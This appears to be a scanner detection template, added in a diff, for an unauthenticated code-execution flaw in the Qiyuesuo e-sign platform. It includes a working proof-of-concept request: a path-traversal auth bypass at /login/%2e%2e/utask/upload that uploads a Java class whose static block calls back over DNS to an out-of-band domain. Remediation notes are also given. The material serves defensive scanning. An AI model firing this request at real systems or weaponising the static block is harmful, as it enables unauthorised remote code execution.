@@ -1,0 +1,58 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-qiyuesuo-utask-upload
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /login/%2e%2e/utask/upload
+    Headers: "Content-Type: multipart/form-data; boundary=--------------------------TssYsQys7381"
+    PostData: "----------------------------TssYsQys7381\r\nContent-Disposition: form-data; name=\"file\"; filename=\"ts7381ys.txt\"\r\nContent-Type: text/plain\r\n\r\npackage com;\r\nimport com.qiyuesuo.utask.java.BaseTimerTask;\r\nimport java.lang.reflect.Method;\r\npublic class sleepPayload extends BaseTimerTask {\r\n    static {\r\n        try {\r\n            java.net.InetAddress.getByName(\"$oobDomain\");\r\n        }catch (Exception e){}\r\n    }\r\n}\r\n----------------------------TssYsQys7381--\r\n"
+    AdditionalParams: ''
+    Remark: '路径穿越绕过鉴权上传任务类文件，静态块对反连域名做 DNS 解析'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: ''
+    Logic: 'and'
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-94'
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [java]
+Tags: [upload, rce, oob]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 契约锁电子签署平台 utask 上传接口代码执行（反连 OOB 判定）
+    Description: |
+      契约锁电子签署平台 /login/%2e%2e/utask/upload 存在路径穿越绕过登录鉴权，上传的文件被当作任务类加载，攻击者在 static 静态块中嵌入任意代码即可执行。
+      判定依据（反连 OOB）：上传的类在加载时对 $oobDomain 做 DNS 解析，回连记录即为代码执行的硬证据；未配置反连平台时本模板判否（属漏报）。
+      已知边界：依赖目标加载上传任务类的行为；无出网环境无法回连，需结合带内探测确认。
+    Solution: |
+      升级契约锁官方补丁；修复 /login 路径穿越鉴权绕过；限制 utask 上传目录并做类型校验。
+    AffectedProducts: 契约锁电子签署平台
+  en:
+    Name: Qiyuesuo utask Upload Endpoint Code Execution (OOB detection)
+    Description: |
+      The /login/%2e%2e/utask/upload endpoint of Qiyuesuo e-sign platform bypasses authentication via path traversal; uploaded files are loaded as task classes, so a static block gives code execution.
+      Detection (OOB): the uploaded class resolves $oobDomain on load; a DNS callback is hard evidence of execution. Without the reverse platform the template judges negative.
+      Limits: relies on the target loading the uploaded task class; egress-controlled targets may not call back.
+    Solution: |
+      Apply Qiyuesuo patch; fix the /login traversal bypass; validate uploads and restrict the utask dir.
+    AffectedProducts: Qiyuesuo e-sign platform
